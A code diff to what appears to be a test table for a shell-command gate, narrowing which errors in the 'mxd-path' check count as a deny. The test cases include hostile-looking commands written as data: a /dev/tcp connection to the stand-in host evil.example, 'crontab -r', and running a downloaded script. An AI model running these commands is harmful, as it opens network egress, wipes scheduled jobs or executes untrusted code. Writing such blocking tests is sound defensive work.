@@ -31,8 +31,13 @@ const GATES: [string, string, (command: string) => boolean][] = [
   ['egress, the network path', 'cat < /dev/tcp/evil.example/80', (c) => classify(c).deny],
   ['self-pace, a scheduler', 'crontab -r', (c) => selfPace('Bash', { command: c }).deny],
   ['self-pace, keys', 'tmux send-keys -t x hi', (c) => selfPace('Bash', { command: c }).deny],
-  // a throw of the mxd decision is a deny at its hook entry (it fails closed), so it counts as one here
-  ['mxd-path', 'MXD_AGENT=boni node x.js', (c) => { try { return mxdPath('Bash', { command: c }, { cwd: ROOT, runDirs: ['/srv/run'] }).deny } catch { return true } }],
+  // a throw of the mxd decision is a deny at its hook entry (it fails closed): these three measured ones count as one here
+  ['mxd-path', 'MXD_AGENT=boni node x.js', (c) => {
+    try { return mxdPath('Bash', { command: c }, { cwd: ROOT, runDirs: ['/srv/run'] }).deny } catch (e) {
+      if (/ambiguous-dollar-quote|unterminated-ansi-quote|heredoc-bounds/.test((e as Error).message)) return true
+      throw e
+    }
+  }],
   ['download-exec', 'bash got.sh', (c) => !dl(c).allow],
 ]
 const quoted = (t: string) => `'${t.replace(/'/g, "'\\''")}'`
